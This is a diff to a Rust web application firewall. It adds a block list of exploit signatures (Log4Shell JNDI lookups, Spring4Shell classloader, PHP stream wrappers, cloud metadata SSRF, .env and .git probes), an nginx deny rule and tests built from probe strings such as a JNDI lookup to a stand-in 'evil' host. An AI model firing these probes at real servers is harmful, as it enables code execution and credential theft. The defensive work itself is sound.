@@ -348,6 +348,26 @@ pub fn evaluate_waf(
             rule: "injection",
         });
     }
+    // Virtual patches for high-signal exploit patterns (Log4Shell,
+    // Spring4Shell, PHP filter chains, cloud metadata SSRF, secrets probing).
+    const VIRTUAL_PATCH: [&str; 7] = [
+        "${jndi:",
+        "class.module.classloader",
+        "php://filter",
+        "php://input",
+        "169.254.169.254",
+        "/.git/config",
+        "/.env",
+    ];
+    if VIRTUAL_PATCH
+        .iter()
+        .any(|pattern| uri_lower.contains(pattern) || query_lower.contains(pattern))
+    {
+        return Some(WafHit {
+            status: 403,
+            rule: "virtual_patch",
+        });
+    }
     if waf.level == "strict"
         && !["GET", "HEAD", "POST", "PUT", "PATCH", "DELETE", "OPTIONS"]
             .iter()
@@ -799,6 +819,7 @@ fn render_protection(out: &mut String, waf: &Waf, headers: &SecHeaders) {
         out.push_str("    server_tokens off;\n");
         out.push_str("    if ($request_uri ~* \"(\\.\\./|\\.%2e|%2e%2e|/etc/passwd|/proc/self)\") { return 403; }\n");
         out.push_str("    if ($query_string ~* \"(union[\\+]?select|sleep\\(|benchmark\\(|<script|javascript:|into[\\+]?outfile)\") { return 403; }\n");
+        out.push_str("    if ($request_uri ~* \"(\\$\\{jndi:|class\\.module\\.classloader|php://filter|php://input|169\\.254\\.169\\.254|/\\.git/config|/\\.env)\") { return 403; }\n");
         if waf.level == "strict" {
             out.push_str("    if ($request_method !~ ^(GET|HEAD|POST|PUT|PATCH|DELETE|OPTIONS)$) { return 405; }\n");
         }
@@ -1058,6 +1079,21 @@ mod tests {
                 hit(403, "injection")
             );
         }
+        for probe in [
+            "/?x=${jndi:ldap://evil/a}",
+            "/?class.module.classLoader=foo",
+            "/?q=php://filter/convert.base64-encode/resource=index",
+            "/.env",
+            "/.git/config",
+            "/?url=http://169.254.169.254/latest/meta-data/",
+        ] {
+            let (uri, query) = probe.split_once('?').unwrap_or((probe, ""));
+            assert_eq!(
+                evaluate_waf(&waf, "GET", uri, query, ""),
+                hit(403, "virtual_patch"),
+                "probe {probe}"
+            );
+        }
         assert_eq!(
             evaluate_waf(&waf, "GET", "/blog/post?a=1", "q=hello", "Mozilla/5.0"),
             None
@@ -1140,7 +1176,7 @@ mod tests {
             .filter_map(|line| line.split("return ").nth(1))
             .map(|rest| rest.split_whitespace().next().unwrap_or(""))
             .collect();
-        assert_eq!(returns, ["403;", "403;", "405;", "403;", "414;"]);
+        assert_eq!(returns, ["403;", "403;", "403;", "405;", "403;", "414;"]);
         assert_eq!(
             evaluate_waf(&waf, "GET", "/../x", "", "").unwrap().status,
             403
